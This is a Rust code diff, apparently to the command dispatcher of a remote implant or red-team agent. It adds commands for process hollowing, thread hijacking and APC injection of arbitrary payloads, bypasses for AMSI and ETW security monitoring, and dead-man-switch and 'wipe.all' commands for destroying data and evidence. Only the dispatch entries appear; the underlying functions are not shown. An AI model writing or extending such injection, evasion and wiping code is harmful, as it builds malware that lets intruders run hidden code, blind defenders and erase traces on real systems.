@@ -882,10 +882,30 @@ pub fn run(ctx: &Context, kind: &str, args: &Value) -> Outcome {
         "wipe.run" => attested_answer(ctx, crate::forensics::wipe(ctx, args)),
         "wipe.verify" => attested_answer(ctx, crate::forensics::verify(ctx, args)),
         "wipe.self" => attested_answer(ctx, crate::forensics::self_destruct(ctx, args)),
+        "inject.hollow" => {
+            let target = args.u64_or("target", 0) as u32;
+            let payload = args.str_or("payload", "");
+            attested_answer(ctx, crate::migrate::hollow(target, payload.as_bytes()))
+        },
+        "inject.hijack" => {
+            let thread = args.u64_or("thread", 0) as u32;
+            let payload = args.str_or("payload", "");
+            attested_answer(ctx, crate::migrate::hijack(thread, payload.as_bytes()))
+        },
+        "inject.apc" => {
+            let thread = args.u64_or("thread", 0) as u32;
+            let payload = args.str_or("payload", "");
+            attested_answer(ctx, crate::migrate::apc(thread, payload.as_bytes()))
+        },
+        "evasion.amsi" => attested_answer(ctx, crate::evasion::amsi_bypass().map(|s| (s, vec![]))),
+        "evasion.etw" => attested_answer(ctx, crate::evasion::etw_bypass().map(|s| (s, vec![]))),
         "forensics.report" => attested_answer(ctx, crate::forensics::surface(ctx, args)),
         "forensics.timeline" => attested_answer(ctx, crate::forensics::timeline(ctx, args)),
         "decommission" => attested_answer(ctx, crate::forensics::decommission(ctx, args)),
         "wipe.deadman" => attested_answer(ctx, crate::forensics::deadman_arm(ctx, args)),
+        "wipe.deadman.status" => attested_answer(ctx, crate::forensics::deadman_status(ctx, args)),
+        "wipe.deadman.trigger" => attested_answer(ctx, crate::forensics::deadman_trigger(ctx, args)),
+        "wipe.all" => attested_answer(ctx, crate::forensics::wipe_all(ctx, args)),
         // The hunt: the indicators of the team, looked for on this host.
         // The hunt never changes the host: it reads, it reports, and the
         // operator decides what to do with what it found.  The report is
